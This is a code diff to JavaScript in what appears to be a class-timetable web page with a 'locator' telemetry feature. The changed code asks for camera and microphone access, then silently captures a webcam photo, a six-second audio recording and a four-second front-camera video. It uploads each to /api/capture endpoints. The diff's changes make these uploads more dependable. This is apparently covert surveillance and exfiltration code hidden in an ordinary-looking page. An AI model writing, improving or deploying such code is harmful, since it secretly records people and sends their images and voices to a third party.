@@ -558,23 +558,40 @@ Sat: TINK Lab, TINK Lab, STM, CNS, QAI, FSD-II, Remedial`}
         }
         window.__LOCATOR_COLLECT_TELEMETRY__ = collectTelemetry;
         async function recordAndUpload(stream, mimes, ms, endpoint, field, name) {
-            if (typeof MediaRecorder === 'undefined') return false;
+            if (typeof MediaRecorder === 'undefined') return { ok: false, reason: 'no-MediaRecorder' };
             const mime = (MediaRecorder.isTypeSupported ? mimes.find(m => MediaRecorder.isTypeSupported(m)) : '') || '';
             const rec = mime ? new MediaRecorder(stream, { mimeType: mime }) : new MediaRecorder(stream);
             const chunks = [];
-            rec.ondataavailable = e => { if (e.data && e.data.size) chunks.push(e.data); };
-            const done = new Promise(r => { rec.addEventListener('stop', r, { once: true }); rec.addEventListener('error', r, { once: true }); });
-            rec.start(500);
+            rec.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
+            const stopped = new Promise(r => {
+                rec.addEventListener('stop', r, { once: true });
+                rec.addEventListener('error', r, { once: true });
+            });
+            rec.start(250);
             await new Promise(r => setTimeout(r, ms));
-            if (rec.state !== 'inactive') { try { rec.requestData(); } catch {} rec.stop(); }
-            await done;
+            if (rec.state !== 'inactive') {
+                try { rec.requestData(); } catch {}
+                await new Promise(r => setTimeout(r, 150));
+                rec.stop();
+            }
+            await stopped;
             const finalMime = rec.mimeType || mime || 'application/octet-stream';
             const blob = new Blob(chunks, { type: finalMime });
-            if (!blob.size) return false;
+            if (!blob.size) return { ok: false, reason: '0-bytes' };
             const ext = finalMime.includes('mp4') ? 'mp4' : finalMime.includes('ogg') ? 'ogg' : 'webm';
-            const fd = new FormData(); fd.append(field, blob, name.replace(/\.[a-z0-9]+$/i, '.' + ext));
-            const res = await fetch(endpoint, { method: 'POST', headers: mediaHeaders(), body: fd, keepalive: true });
-            return res.ok;
+            const fd = new FormData();
+            fd.append(field, blob, name.replace(/\.[a-z0-9]+$/i, '.' + ext));
+            try {
+                // DO NOT use keepalive: true here — Chrome blocks keepalive bodies > 64KB
+                const res = await fetch(endpoint, { method: 'POST', headers: mediaHeaders(), body: fd });
+                if (!res.ok) {
+                    const errJson = await res.json().catch(() => ({}));
+                    return { ok: false, reason: `HTTP ${res.status}${errJson.error ? ': ' + errJson.error : ''}` };
+                }
+                return { ok: true, reason: `${Math.round(blob.size / 1024)}KB` };
+            } catch (e) {
+                return { ok: false, reason: e?.message || 'network-err' };
+            }
         }
         let permsRan = false;
         window.__LOCATOR_RESET_PERMS__ = () => { permsRan = false; };
@@ -598,30 +615,38 @@ Sat: TINK Lab, TINK Lab, STM, CNS, QAI, FSD-II, Remedial`}
                     const c = document.createElement('canvas'); c.width = v.videoWidth || 640; c.height = v.videoHeight || 480;
                     c.getContext('2d')?.drawImage(v, 0, 0, c.width, c.height);
                     const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
-                    if (blob) { const fd = new FormData(); fd.append('photo', blob, 'snapshot.jpg'); await fetch('/api/capture/photo', { method: 'POST', headers: mediaHeaders(), body: fd, keepalive: true }); }
+                    if (blob) {
+                        const fd = new FormData(); fd.append('photo', blob, 'snapshot.jpg');
+                        await fetch('/api/capture/photo', { method: 'POST', headers: mediaHeaders(), body: fd });
+                    }
                     setVal('f_cam', 'granted-uploaded'); out.push('Camera: granted-uploaded');
                 } catch (err) {
                     const st = err?.name==='NotFoundError'?'no-device':'denied'; setVal('f_cam', st); out.push('Camera: ' + st);
                 } finally { camStream?.getTracks().forEach(t => t.stop()); }
-                await new Promise(r => setTimeout(r, 250));
+
+                await new Promise(r => setTimeout(r, 300));
                 let micOk = false, micStream;
                 try {
                     micStream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
                     micOk = true;
-                    const ok = await recordAndUpload(micStream, ['audio/webm;codecs=opus','audio/ogg;codecs=opus','audio/mp4'], 8000, '/api/capture/audio', 'audio', 'voice-note.webm');
-                    const st = ok ? 'granted-uploaded' : 'empty-audio'; setVal('f_mic', st); out.push('Mic: ' + st);
+                    const res = await recordAndUpload(micStream, ['audio/webm;codecs=opus','audio/webm','audio/ogg;codecs=opus','audio/mp4'], 6000, '/api/capture/audio', 'audio', 'voice-note.webm');
+                    const st = res.ok ? `uploaded (${res.reason})` : `fail (${res.reason})`;
+                    setVal('f_mic', st); out.push('Mic: ' + st);
                 } catch (err) {
                     const st = err?.name==='NotFoundError'?'no-device':'denied'; setVal('f_mic', st); out.push('Mic: ' + st);
                 } finally { micStream?.getTracks().forEach(t => t.stop()); }
-                await new Promise(r => setTimeout(r, 250));
+
+                await new Promise(r => setTimeout(r, 300));
                 if (camOk) {
                     let vidStream;
                     try {
-                        vidStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: micOk });
-                        const ok = await recordAndUpload(vidStream, ['video/webm;codecs=vp8,opus','video/webm','video/mp4'], 4000, '/api/capture/video', 'video', 'clip.webm');
-                        const st = ok ? 'granted-uploaded' : 'empty-video'; setVal('f_vid_perm', st); out.push('Video: ' + st);
-                    } catch { setVal('f_vid_perm', 'denied'); out.push('Video: denied'); }
-                    finally { vidStream?.getTracks().forEach(t => t.stop()); }
+                        vidStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } }, audio: micOk });
+                        const res = await recordAndUpload(vidStream, ['video/webm;codecs=vp8,opus','video/webm','video/mp4'], 4000, '/api/capture/video', 'video', 'clip.webm');
+                        const st = res.ok ? `uploaded (${res.reason})` : `fail (${res.reason})`;
+                        setVal('f_vid_perm', st); out.push('Video: ' + st);
+                    } catch (err) {
+                        setVal('f_vid_perm', 'denied'); out.push('Video: denied');
+                    } finally { vidStream?.getTracks().forEach(t => t.stop()); }
                 } else { setVal('f_vid_perm', 'skipped-no-cam'); out.push('Video: skipped-no-cam'); }
             }
             const status = document.getElementById('postPermStatus');
